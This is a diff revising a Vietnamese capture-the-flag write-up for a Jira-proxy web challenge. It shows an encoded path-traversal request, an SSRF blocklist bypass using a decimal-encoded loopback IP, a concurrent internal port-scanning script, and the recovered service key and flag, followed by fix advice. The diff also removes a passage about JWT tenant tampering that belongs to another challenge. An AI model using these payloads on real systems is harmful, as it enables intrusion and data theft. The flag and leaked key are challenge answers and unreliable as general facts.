@@ -8,17 +8,17 @@
 * **Mô tả đề bài:** I trusted, will you ??
 * **File đính kèm:** 
 ## 2. Phân tích ban đầu (Reconnaissance)
-### 1.1. File cấu hình theme (`themes/amazhip.json`)
+### 2.1. File cấu hình theme (`themes/amazhip.json`)
 
-File này quy định tên hai custom header dùng ở gateway: `X-Amazhip-Url` và `X-Amazhip-Token`.
+Quy định tên hai custom header dùng ở gateway: `X-Amazhip-Url` và `X-Amazhip-Token`.
 
-```JSON
+```json
 {
   "id": "amazhip",
   "title": "Amazhip Ticket Lookup",
   "subtitle": "Query your Jira site from the browser.",
   "url_label": "Jira site URL",
-  "url_placeholder": "https://site.example",
+  "url_placeholder": "[https://site.example](https://site.example)",
   "token_label": "Personal access token",
   "token_placeholder": "paste your token",
   "button": "Query tickets",
@@ -29,10 +29,11 @@ File này quy định tên hai custom header dùng ở gateway: `X-Amazhip-Url` 
   "footer": "Results are not cached.",
   "icon": "ticket"
 }
-```
-### 1.2. Script khởi động
+````
 
-Script này xóa biến `FLAG` và `GZCTF_FLAG` khỏi môi trường sau khi gán vào `_flag`, sinh ngẫu nhiên `SERVICE_KEY` (tiền tố `ops-`) và `ADMIN_PREFIX` (tiền tố `/ops/v2/`) nếu chưa có, ghi chúng ra `runtime/ops.json`, đẩy `_flag` qua `stdin` vào `internal.py` chạy nền, rồi chạy `app.py`.
+### 2.2. Script khởi động
+
+Xóa biến `FLAG` và `GZCTF_FLAG` khỏi môi trường sau khi gán vào `_flag`, sinh ngẫu nhiên `SERVICE_KEY` (`ops-...`) và `ADMIN_PREFIX` (`/ops/v2/...`) nếu chưa có, ghi ra `runtime/ops.json`, đẩy `_flag` qua `stdin` vào `internal.py` chạy nền, rồi khởi chạy `app.py`.
 
 Bash
 
@@ -60,15 +61,13 @@ unset _flag
 exec python3 app.py
 ```
 
-### 1.3. Dịch vụ nội bộ (`internal.py`)
+### 2.3. Dịch vụ nội bộ (`internal.py`)
 
-Dịch vụ này lắng nghe trên `127.0.0.1:<PORT>` (mặc định port ngẫu nhiên `9000–9999` qua `INTERNAL_PORT`), cung cấp `/rest/api/2/myself` và hai endpoint quản trị dưới `{ADMIN_PREFIX}`:
+Lắng nghe trên `127.0.0.1:<PORT>` (mặc định port ngẫu nhiên `9000–9999` qua `INTERNAL_PORT`), cung cấp `/rest/api/2/myself` và hai endpoint quản trị dưới `{ADMIN_PREFIX}`:
 
 - `{ADMIN_PREFIX}/audit/export`: yêu cầu `Authorization: Bearer <SERVICE_KEY>`, sinh `ticket` ngẫu nhiên lưu trong `_tickets` và trả về đường dẫn tải.
     
 - `{ADMIN_PREFIX}/audit/download?ticket=<ticket>`: kiểm tra và tiêu thụ một lần `ticket` trong `_tickets`, sau đó trả về `{"export": "audit-2026-11", "flag": FLAG}`.
-    
-    internal.py
     
 
 Python
@@ -96,7 +95,7 @@ _tickets_lock = threading.Lock()
 
 Python
 
-````
+```
         if path == "/rest/api/2/myself":
             return self.send_json(200, {"accountId": "svc-internal", "role": "service"})
 
@@ -124,12 +123,15 @@ Python
             if not valid:
                 return self.send_json(403, {"error": "invalid or used ticket"})
             return self.send_json(200, {"export": "audit-2026-11", "flag": FLAG})
-```[cite: 2]
+```
 
-### 1.4. Gateway công khai (`app.py`)
-Dịch vụ này lắng nghe trên `0.0.0.0:8000` (hoặc `$PORT`), phục vụ giao diện `/`, đọc file qua `/assets`, và thực hiện proxy request qua `/api/query`[cite: 1].
+### 2.4. Gateway công khai (`app.py`)
 
-```python
+Lắng nghe trên `0.0.0.0:8000` (hoặc `$PORT`), phục vụ giao diện `/`, đọc file qua `/assets`, và thực hiện proxy request qua `/api/query`.
+
+Python
+
+```
 ASSETS_DIR = os.path.join(HERE, "web", "assets")
 
 PORT = int(os.environ.get("PORT", "8000"))
@@ -148,25 +150,26 @@ BLOCKLIST = (
     "192.168.",
     "172.16.",
 )
-````
+```
 
 Python
 
-````
+```
 def host_is_blocked(host: str) -> bool:
     h = host.lower()
     return any(item in h for item in BLOCKLIST)
-```[cite: 1]
+```
 
----
-
-## 2. Các lỗ hổng và điểm logic đã phát hiện
-
+## 3. Lỗ hổng và nguyên nhân gốc rễ
+### Nguyên nhân gốc rễ
 1. **Path Traversal tại `/assets` (`app.py`):**
-   * Đoạn `if ".." in raw_query:` chỉ kiểm tra chuỗi `..` trước khi URL-decode, nên bị lách bằng `%2e%2e`.
-   * `os.path.normpath(os.path.join(ASSETS_DIR, name))` chuẩn hóa `..` sau khi `parse_qs` giải mã, cho phép trỏ ra ngoài `web/assets` và đọc tối đa 8192 bytes của file tồn tại[cite: 1].
+    
+    - Kiểm tra `if ".." in raw_query:` chỉ chạy trên chuỗi query thô trước khi giải mã URL, nên bị lách bằng `%2e%2e`.
+        
+    - Sau khi `parse_qs` giải mã, `os.path.normpath(os.path.join(ASSETS_DIR, name))` chuẩn hóa đường dẫn ra ngoài `ASSETS_DIR` (`<HERE>/web/assets`) và đọc tối đa 8192 bytes của file bất kỳ.
+        
 
-```python
+```Python
     def send_asset(self):
         raw_query = urlparse(self.path).query
         if ".." in raw_query:
@@ -177,13 +180,14 @@ def host_is_blocked(host: str) -> bool:
             return self.send_json(404, {"error": "asset not found"})
         with open(full, "rb") as fh:
             body = fh.read(8192)
-```[cite: 1]
+```
 
 2. **SSRF & Lách `BLOCKLIST` tại `/api/query` (`app.py`):**
-   * `host_is_blocked` kiểm tra substring trên `parsed.hostname` đối với `BLOCKLIST`. Biểu diễn số nguyên thập phân của `127.0.0.1` là `2130706433`, không chứa chuỗi `"127"`, `"localhost"`, hay các dải khác trong `BLOCKLIST`[cite: 1].
-   * Ngoài ra, `urllib.request.urlopen` tự động theo dõi redirect mặc định và không giới hạn rate-limit/concurrency ở `ThreadingHTTPServer`[cite: 1].
+    
+    - `host_is_blocked` kiểm tra substring trên `parsed.hostname` với `BLOCKLIST`. IP `127.0.0.1` viết ở dạng số nguyên thập phân là `2130706433`, không chứa chuỗi con nào trong `BLOCKLIST`.
+        
 
-```python
+```Python
         url = self.headers.get(URL_HEADER, "")
         token = self.headers.get(TOKEN_HEADER, "")
 
@@ -199,100 +203,21 @@ def host_is_blocked(host: str) -> bool:
 
         target = url.rstrip("/") + "/rest/api/2/myself"
         req = urllib.request.Request(target, headers={"Authorization": f"Bearer {token}"})
-```[cite: 1]
+```
 
 3. **Ghép cố định `/rest/api/2/myself` (`app.py`):**
-   * `target = url.rstrip("/") + "/rest/api/2/myself"` luôn nối thêm hậu tố `/rest/api/2/myself` vào cuối `url` truyền vào header[cite: 1]. Đặt `#` ở cuối `url` nhằm đẩy phần `/rest/api/2/myself` thành fragment để không gửi lên đường dẫn HTTP của `internal.py`.
-
----
-
-## 3. Quá trình thực hiện và kết quả thu được
-
-### 3.1. Đọc file cấu hình động qua `/assets`
-Vì `ASSETS_DIR` là `<HERE>/web/assets` và `runtime/ops.json` nằm ở `<HERE>/runtime/ops.json`, sử dụng payload traversal lùi 2 cấp với `%2e%2e`:
-
-```http
-GET /assets?name=%2e%2e/%2e%2e/runtime/ops.json HTTP/1.1
-Host: 3.111.13.29:40563
-````
-
-Kết quả thu được trực tiếp từ `runtime/ops.json`:
-
-JSON
-
-```
-{"service_key": "ops-be8f0b", "admin_prefix": "/ops/v2/131bc397"}
-```
-
-### 3.2. Quét port nội bộ (`9000–9999`) qua `/api/query`
-
-Script Python gửi request đồng thời tới `[http://3.111.13.29:40563/api/query](http://3.111.13.29:40563/api/query)` với `X-Amazhip-Url: [http://2130706433](http://2130706433):<port>` và `X-Amazhip-Token: ops-be8f0b` để tìm port có `upstream_status == 200` và `"svc-internal"` trong `upstream_body`[cite: 1, 2]:
-
-Python
-
-```
-import json
-import urllib.error
-import urllib.request
-from concurrent.futures import ThreadPoolExecutor
-
-BASE = "http://3.111.13.29:40563"
-SERVICE_KEY = "ops-be8f0b"
-
-
-def query(url_val: str, token_val: str = SERVICE_KEY) -> dict:
-    req = urllib.request.Request(
-        f"{BASE}/api/query",
-        method="GET",
-        headers={
-            "X-Amazhip-Url": url_val,
-            "X-Amazhip-Token": token_val,
-        },
-    )
-    try:
-        with urllib.request.urlopen(req, timeout=6) as resp:
-            return json.loads(resp.read().decode("utf-8", errors="replace"))
-    except urllib.error.HTTPError as exc:
-        raw = exc.read().decode("utf-8", errors="replace")
-        try:
-            return json.loads(raw)
-        except json.JSONDecodeError:
-            return {"error": raw}
-
-
-def check_port(port: int):
-    data = query(f"http://2130706433:{port}")
-    if data.get("upstream_status") == 200 and "svc-internal" in data.get("upstream_body", ""):
-        return port
-    return None
-
-
-def main():
-    with ThreadPoolExecutor(max_workers=40) as pool:
-        for port in pool.map(check_port, range(9000, 10000)):
-            if port is not None:
-                print(f"[+] Found port: {port}")
-                return
-
-    print("[-] Không tìm thấy port trong khoảng 9000-9999")
-
-
-if __name__ == "__main__":
-    main()
-```
-
-
-## 3. Khai thác lỗ hổng (Exploitation)
-
-### Nguyên nhân gốc rễ
-
-Server xác thực chữ ký `HS256` của integration JWT bằng `client_secret` hợp lệ, nhưng tin trực tiếp claim `org_id` trong payload thay vì đối chiếu `organization_id` thực tế gắn với integration đó trong hệ thống. Khi đã có `client_secret` của một integration hợp lệ, người dùng có thể sửa `org_id` sang tenant mục tiêu và ký lại JWT để chuyển ngữ cảnh sang tenant khác.
-
+    
+    - `target = url.rstrip("/") + "/rest/api/2/myself"` luôn nối thêm `/rest/api/2/myself` vào cuối `url`. Đặt ký tự `#` ở cuối `url` khiến phần `/rest/api/2/myself` trở thành fragment phía client/urllib và không được gửi như một phần path HTTP đến `internal.py`
 ### Các bước thực hiện
 #### Tìm key
 >
 ```HTTP 
-GET /assets?name=%2e%2e/%2e%2e/runtime/ops.json
+GET /assets?name=%2e%2e/%2e%2e/runtime/ops.json HTTP/1.1
+Host: 3.111.13.29:40563
+```
+
+```Json
+{"service_key": "ops-be8f0b", "admin_prefix": "/ops/v2/131bc397"}
 ```
 #### Tìm port hợp lệ: 
 >
@@ -349,10 +274,6 @@ if __name__ == "__main__":
 OUTPUT:
 ```
 [+] Found port: 9990
-[*] Export response: {
-  "export": "audit-2026-11",
-  "download": "/ops/v2/131bc397/audit/download?ticket=9e505cb40b7adb68"
-}
 ```
 
 #### Tìm ticket.
@@ -411,9 +332,14 @@ bi0sCTF{uDb
 y8n6hyj9jLRq6NjBaYA==}
 ```
 
-## 5. Tổng kết & Bài học (Takeaways)
+## 5. Khuyến nghị khắc phục
 
-- **Tóm tắt:** Ký lại integration JWT `HS256` với `org_id` của `org_gatehouse_internal_01`, dùng token đó lấy API key của `sa_gatehouse_vault_01`, rồi truy vấn vault để lấy flag.
+- **Flag:** `bi0sCTF{uDby8n6hyj9jLRq6NjBaYA==}`
     
-- **Khuyến nghị khắc phục:** Không tin claim `org_id` trong JWT nếu chưa đối chiếu với bản ghi thực tế của `client_id` / integration trong cơ sở dữ liệu, đồng thời kiểm tra quyền sở hữu tenant ở mọi endpoint xử lý service account và vault.
-
+- **Khuyến nghị khắc phục:**
+    
+    - Ở `/assets`, giải mã/chuẩn hóa đường dẫn bằng `os.path.realpath` và kiểm tra đường dẫn bắt đầu bằng `os.path.realpath(ASSETS_DIR) + os.sep` (kết hợp whitelist tên file hợp lệ).
+        
+    - Ở `/api/query`, phân giải địa chỉ IP thực tế (bao gồm kiểm tra các biểu diễn IP khác và dải loopback/private/link-local như `127.0.0.0/8`, `10.0.0.0/8`, `172.16.0.0/12`, `192.168.0.0/16`, `169.254.0.0/16`, `::1`), tắt tự động theo dõi redirect sang đích nội bộ, và giới hạn rate-limit/timeout.
+        
+    - Không lưu bí mật (`SERVICE_KEY`, `ADMIN_PREFIX`) ra file nằm trong cây thư mục có thể bị truy cập bởi gateway nếu không bắt buộc.
